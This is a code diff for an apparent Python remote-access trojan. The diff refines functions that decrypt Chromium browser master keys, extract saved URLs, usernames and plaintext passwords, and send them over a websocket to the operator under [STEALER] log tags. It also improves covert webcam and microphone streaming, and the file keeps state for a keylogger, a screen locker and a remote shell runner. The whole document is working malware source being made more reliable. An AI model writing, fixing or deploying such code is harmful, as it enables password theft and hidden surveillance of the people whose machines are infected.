@@ -59,7 +59,9 @@ _send_queue = queue.Queue(maxsize=300)
 
 _stream_running = False
 _mic_running = False
+_mic_stream = None
 _cam_running = False
+_cam_cap = None
 _locker_window = None
 _kl_running = False
 _kl_hook = None
@@ -378,7 +380,9 @@ def _read_browser_master_key(local_state_path):
         enc_key = base64.b64decode(enc_key_b64)
         if enc_key[:5] == b"DPAPI": enc_key = enc_key[5:]
         return win32crypt.CryptUnprotectData(enc_key, None, None, None, 0)[1]
-    except: return None
+    except Exception as e:
+        send_ws_json({"type": "log", "text": f"[STEALER] key error: {e}"})
+        return None
 
 def _decrypt_v10(ciphertext, master_key):
     if ciphertext is None or master_key is None: return None
@@ -402,7 +406,7 @@ def _decrypt_v10(ciphertext, master_key):
 def _copy_sqlite(src, dst):
     if sqlite3 is None: return False
     try:
-        s = sqlite3.connect(src, timeout=5)
+        s = sqlite3.connect(src, timeout=3)
         d = sqlite3.connect(dst)
         s.backup(d)
         d.close(); s.close()
@@ -438,7 +442,8 @@ def _collect_browser(name, user_data_dir):
                 except: plain = None
             if plain: out.append(f"[{name}] {url} | {user} | {plain}")
         conn.close()
-    except: pass
+    except Exception as e:
+        send_ws_json({"type": "log", "text": f"[STEALER] {name} error: {e}"})
     finally:
         try: os.remove(tmp)
         except: pass
@@ -469,6 +474,7 @@ def steal_all():
         send_ws_json({"type": "log", "text": "\n=== BROWSER PASSWORDS ==="})
         for name, path in browsers.items():
             if not path or not os.path.isdir(path): continue
+            send_ws_json({"type": "log", "text": f"[STEALER] checking {name}..."})
             try:
                 res = _collect_browser(name, path)
                 if res: send_ws_json({"type": "log", "text": "\n".join(res)})
@@ -623,34 +629,25 @@ def stream_screen(fps=30, quality=80, maxw=1280):
     finally: _stream_running = False
 
 def stream_webcam():
-    global _cam_running
+    global _cam_running, _cam_cap
     if not cv2: return
     if _cam_running: return
     _cam_running = True
-    cap = None
     try:
-        # Пробуем разные бекенды
-        for backend in (cv2.CAP_DSHOW, cv2.CAP_MSMF, cv2.CAP_ANY):
-            cap = cv2.VideoCapture(0, backend)
-            if cap.isOpened():
-                break
-            cap.release()
-            cap = None
-            time.sleep(0.5)
-            
-        if not cap:
-            send_ws_json({"type": "log", "text": "[CAM] Не удалось открыть камеру"})
-            return
-            
-        cap.set(cv2.CAP_PROP_FRAME_WIDTH, 640)
-        cap.set(cv2.CAP_PROP_FRAME_HEIGHT, 480)
-        cap.set(cv2.CAP_PROP_FPS, 15)
+        # Винда любит кэшировать камеры, один простой вызов работает лучше всего
+        _cam_cap = cv2.VideoCapture(0)
+        _cam_cap.set(cv2.CAP_PROP_FRAME_WIDTH, 640)
+        _cam_cap.set(cv2.CAP_PROP_FRAME_HEIGHT, 480)
+        _cam_cap.set(cv2.CAP_PROP_FPS, 15)
         
-        # Ждем инициализации
-        time.sleep(1.0)
+        time.sleep(1.5) # Ждем инициализации
         
         while _cam_running:
-            ret, frame = cap.read()
+            if not _cam_cap.isOpened():
+                send_ws_json({"type": "log", "text": "[CAM] Камера не открыта"})
+                break
+                
+            ret, frame = _cam_cap.read()
             if not ret:
                 time.sleep(0.1)
                 continue
@@ -661,11 +658,12 @@ def stream_webcam():
     except Exception as e:
         send_ws_json({"type": "log", "text": f"[CAM] Ошибка: {e}"})
     finally:
-        if cap: cap.release()
+        if _cam_cap: _cam_cap.release()
+        _cam_cap = None
         _cam_running = False
 
 def stream_mic():
-    global _mic_running
+    global _mic_running, _mic_stream
     if sd is None or np is None: return
     if _mic_running: return
     _mic_running = True
@@ -678,11 +676,17 @@ def stream_mic():
         except: pass
 
     try:
-        with sd.InputStream(channels=1, samplerate=44100, dtype="float32", callback=callback, blocksize=2048):
-            while _mic_running: time.sleep(0.1)
+        _mic_stream = sd.InputStream(channels=1, samplerate=44100, dtype="float32", callback=callback, blocksize=2048)
+        _mic_stream.start() # <--- ОБЯЗАТЕЛЬНО
+        while _mic_running: time.sleep(0.1)
     except Exception as e:
         send_ws_json({"type": "log", "text": f"[MIC] {e}"})
-    finally: _mic_running = False
+    finally:
+        _mic_running = False
+        if _mic_stream:
+            try: _mic_stream.stop(); _mic_stream.close()
+            except: pass
+        _mic_stream = None
 
 # --- КОМАНДЫ ---
 def _run_cmd_shell(cmd):
